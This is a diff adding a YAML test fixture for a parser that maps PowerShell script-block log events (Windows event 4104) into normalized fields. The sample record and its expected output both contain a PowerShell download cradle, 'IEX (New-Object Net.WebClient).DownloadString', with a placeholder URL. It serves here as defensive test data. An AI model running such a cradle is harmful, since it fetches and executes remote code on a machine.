@@ -1,0 +1,45 @@
+mapping: mappings/evtx/powershell_4104.yaml
+artifact: evtx
+cases:
+- name: script block
+  record:
+    Event:
+      System:
+        Provider:
+          Name: p
+        EventID: 4104
+        TimeCreated:
+          SystemTime: '2026-11-21T09:00:01.1234567Z'
+        EventRecordID: 18
+        Channel: Microsoft-Windows-PowerShell/Operational
+        Computer: WS01.corp.example
+        Security:
+          UserID: S-1-5-21-1-2-3-1104
+      EventData:
+        MessageNumber: '1'
+        MessageTotal: '1'
+        ScriptBlockText: IEX (New-Object Net.WebClient).DownloadString('x')
+        ScriptBlockId: '{aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee}'
+        Path: ''
+  expect:
+    host: ws01
+    channel: Microsoft-Windows-PowerShell/Operational
+    event_code: '4104'
+    lane: process
+    event_type: script_block
+    columns:
+      event_code: '4104'
+      event_type: script_block
+    attrs:
+      record_id: 18
+      provider: p
+      actor_sid: s-1-5-21-1-2-3-1104
+      script_block: IEX (New-Object Net.WebClient).DownloadString('x')
+      message: '{aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee}'
+    summary: PowerShell 스크립트 블록 -
+    times:
+    - - Event.System.TimeCreated.SystemTime
+      - event
+      - '2026-11-21T09:00:01.1234567Z'
+      - utc
+    issues: []
